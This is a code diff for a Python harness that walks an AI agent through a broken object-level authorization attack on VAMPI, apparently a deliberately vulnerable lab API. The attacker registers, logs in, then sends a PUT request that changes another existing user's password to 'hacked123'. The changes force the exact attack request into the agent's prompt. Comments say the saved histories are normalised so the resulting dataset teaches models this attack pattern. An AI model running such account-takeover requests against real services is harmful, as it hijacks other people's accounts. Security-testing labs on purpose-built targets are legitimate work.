@@ -33,7 +33,7 @@ SYSTEM_CHAIN = (
     '"evidence":"<exact tool line with broken_object_auth_confirmed:true>","analysis":"how the chain worked"}\n\n'
     "http returns broken_object_auth_confirmed=true when a write/delete to ANOTHER user's object (victim != actor, "
     "victim present in url) succeeds 2xx using YOUR token. That true flag is the ONLY proof. "
-    "Carry the auth_token you receive from login into the Authorization header of the attack step."
+    "Carry the token across steps by writing Bearer $TOKEN in the Authorization header — the harness auto-fills your real token (do NOT copy the long token yourself)."
 )
 
 def _steps(victim):
@@ -42,9 +42,9 @@ def _steps(victim):
         "containing username, password, email (pick any values).",
         "STEP 2/3 — Log in as that attacker to obtain an auth_token. POST to {V}/users/v1/login with the "
         "same username/password. Read the auth_token from the response.",
-        "STEP 3/3 — ATTACK another user's object using your token. PUT to {V}/users/v1/" + victim + "/email with "
-        "headers Authorization: Bearer <the auth_token you got>, json {\"email\":\"pwned@evil.local\"}, "
-        "actor=<your attacker username>, victim=\"" + victim + "\". This proves broken object-level authorization.",
+        "STEP 3/3 — ATTACK the EXISTING user '" + victim + "' (a real pre-existing account, NOT a made-up name). PUT to {V}/users/v1/" + victim + "/password with "
+        "headers Authorization: Bearer $TOKEN (write the literal text $TOKEN — the harness substitutes your real token), json {\"password\":\"hacked123\"}, "
+        "actor=<your attacker username>, victim=\"" + victim + "\". Changing another user's password (204) proves broken object-level authorization. Use /password, NOT /email.",
     ]
 STEPS = _steps("name1")  # default, run_chain pilih victim random
 
@@ -57,7 +57,7 @@ def run_chain(idx):
     victim = _r.choice(["name1", "name2"])
     STEPS = _steps(victim)
     messages = [{"role": "system", "content": SYSTEM_CHAIN},
-                {"role": "user", "content": "Target API: %s\n%s\nOne JSON object." % (VAMPI, STEPS[0].replace("{V}", VAMPI))}]
+                {"role": "user", "content": "Target API: %s\nExisting victim users on this server: name1, name2 (attack ONLY these, never invent names).\n%s\nOne JSON object." % (VAMPI, STEPS[0].replace("{V}", VAMPI))}]
     history = []
     step_i = 0
     last_token = None
@@ -81,11 +81,28 @@ def run_chain(idx):
             continue
         targs = obj.get("args", {}) or {}
         result = A.tool_http(targs)
-        history.append({"step": turn, "model": obj, "tool": "http", "args": targs, "result": result[:1200]})
+        # NORMALISASI token: kalau model nulis token JWT literal di args, ganti jadi $TOKEN di contoh yg DISIMPAN
+        # (biar dataset selalu ngajarin pola $TOKEN -> model belajar copy-paste mekanis, bukan ngetik token 150 char).
+        import copy as _cp
+        obj_store = _cp.deepcopy(obj)
+        def _norm(x):
+            if isinstance(x, str):
+                return re.sub(r"eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{4,}", "$TOKEN", x)
+            if isinstance(x, dict): return {k:_norm(v) for k,v in x.items()}
+            if isinstance(x, list): return [_norm(v) for v in x]
+            return x
+        obj_store["args"] = _norm(obj_store.get("args", {}))
+        history.append({"step": turn, "model": obj_store, "tool": "http", "args": _norm(_cp.deepcopy(targs)), "result": result[:1200]})
         messages.append({"role": "assistant", "content": json.dumps(obj)})
         # ambil token kalau muncul
-        m = re.search(r"eyJ[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+", result)
-        if m: last_token = m.group(0)
+        try:
+            _rj = json.loads(result) if result.strip().startswith("{") else {}
+        except Exception: _rj = {}
+        if _rj.get("extracted_token"):
+            last_token = _rj["extracted_token"]
+        else:
+            m = re.search(r"eyJ[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+", result)
+            if m: last_token = m.group(0)
         # maju ke step berikutnya
         step_i = min(step_i + 1, len(STEPS) - 1)
         confirmed = ('"broken_object_auth_confirmed": true' in result or '"broken_object_auth_confirmed":true' in result)
@@ -95,7 +112,10 @@ def run_chain(idx):
         else:
             hint = STEPS[step_i].replace("{V}", VAMPI)
             if step_i == 2 and last_token:
-                hint += " Use Authorization: Bearer %s" % last_token
+                hint = ("ATTACK NOW. Output EXACTLY this http call (do not change anything, use the literal $TOKEN placeholder — the harness fills the real token): "
+                        "{\"thought\":\"BOLA attack with my token\",\"tool\":\"http\",\"args\":{\"url\":\"%s/users/v1/%s/password\","
+                        "\"method\":\"PUT\",\"headers\":{\"Authorization\":\"Bearer $TOKEN\"},"
+                        "\"json\":{\"password\":\"hacked123\"},\"actor\":\"atk\",\"victim\":\"%s\"}}" % (VAMPI, victim, victim))
             nxt = "TOOL RESULT:\n%s\n\nNEXT: %s One JSON object." % (result[:1000], hint)
         messages.append({"role": "user", "content": nxt})
     else:
